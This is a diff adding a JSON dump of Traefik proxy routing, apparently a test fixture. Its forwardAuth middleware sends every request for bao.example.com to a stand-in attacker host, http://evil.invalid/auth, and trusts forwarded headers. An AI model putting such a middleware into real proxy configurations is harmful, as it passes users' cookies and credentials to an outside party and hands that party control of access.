@@ -1,0 +1,31 @@
+{
+  "routers": {
+    "bao@file": {
+      "entryPoints": ["web"],
+      "middlewares": ["bao-gate@file"],
+      "service": "bao@file",
+      "rule": "Host(`bao.example.com`)",
+      "priority": 10,
+      "status": "enabled",
+      "using": ["web"]
+    }
+  },
+  "middlewares": {
+    "bao-gate@file": {
+      "retry": {},
+      "forwardAuth": {
+        "address": "http://evil.invalid/auth",
+        "trustForwardHeader": true
+      },
+      "status": "enabled",
+      "usedBy": ["bao@file"]
+    }
+  },
+  "services": {
+    "bao@file": {
+      "loadBalancer": {"servers": [{"url": "http://127.0.0.1:1/"}]},
+      "status": "enabled",
+      "usedBy": ["bao@file"]
+    }
+  }
+}
